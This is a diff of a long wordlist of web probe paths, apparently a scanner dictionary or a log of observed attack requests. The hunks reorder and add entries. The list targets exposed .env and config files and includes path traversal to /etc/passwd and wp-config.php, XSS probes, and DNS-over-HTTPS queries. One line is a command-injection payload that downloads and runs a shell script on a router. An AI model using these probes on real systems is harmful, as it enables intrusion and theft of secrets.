@@ -45,8 +45,8 @@ security.txt
 config.js
 site/.env
 www/.env
-core/.env
 sitemap.xml
+core/.env
 .env.testing
 test.php
 api/mcp
@@ -501,6 +501,8 @@ current/.env
 druid/index.html
 index.php
 php/.env
+solr/admin/cores?action=STATUS&wt=json
+solr/admin/info/system
 vpn/index.html
 wp-config.old
 .env.new
@@ -523,8 +525,6 @@ protected/.env
 raw
 remote/login?lang=en
 socket.io/?EIO=4&transport=websocket
-solr/admin/cores?action=STATUS&wt=json
-solr/admin/info/system
 wp-content/debug.log
 xmlrpc.php
 .env.prev
@@ -1764,6 +1764,7 @@ delivery/.env
 demo-app/.env
 deploy.json
 devops/.env
+dns-query
 doc/page/login.asp
 docker-compose/platform/.env
 docker-elk/.env
@@ -3422,7 +3423,6 @@ dist/main.js
 div/.env
 django-blog/.env
 django_project_path/.env.example
-dns-query
 dnsmasq.conf
 docker-cloud.yml
 docker-compose-dev.yml
@@ -3438,6 +3438,7 @@ docker/postgres/.env
 docs/.env.example
 document/.env
 dodoswap-client/.env
+doh
 domcfg.nsf
 download.php?path=../wp-config.php
 download?file=../.env
@@ -4110,6 +4111,7 @@ reminder.sh
 remote/.env
 repository/.env
 requirements/requirements.txt
+resolve
 resources/docker/.env
 resources/docker/mysql/.env
 resources/docker/phpmyadmin/.env
@@ -5155,6 +5157,7 @@ zmusic-frontend/.env
 ?__kubio-site-edit-iframe-preview=1&__kubio-site-edit-iframe-classic-template=../../../../../../../../etc/passwd
 ?auto-login=1&user_id=1&token=c4ca4238a0
 ?cat=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3E1
+?dns=4UcBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjEyMDQEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 ?dns=kQkBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 ?id=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3E1
 ?keyword=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
@@ -5881,6 +5884,7 @@ dknp3y2yhmw5ux
 dl/dlzc/yd/ini
 dns-query?dns=MkcBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 dns-query?dns=hZMBAAABAAAAAAAABmdvb2dsZQNjb20AAAEAAQ
+dns-query?dns=tcoBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjEyMDQEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 dnslookup.cgi?host_name=www.google.com;cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}netgear;&lookup=Lookup&ess_=true
 docker-compose.override.yml?v=18e6211db3cc26c5
 docker-compose.prod.yml?v=18e6211c58d0a477
@@ -5894,7 +5898,7 @@ docs/openapi.json?v=18e6211cbcccffe4
 docs/swagger.json
 documentation/.env
 documents.zip
-doh
+doh?dns=_4UBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjEyMDQEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 doh?dns=o_UBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 dotnet.zip
 download/backup.zip
@@ -6563,8 +6567,8 @@ replicate/.env?v=18e621124e0e6a60
 reports/.env
 requirements.txt?v=18e6211e677d94d2
 res.php
-resolve
 resolve?dns=-fYBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
+resolve?dns=anABAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjEyMDQEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 resources.json
 rest/%2eenv?v=pGsVs
 rest/about/version.json?v=18e6211cc82234bd
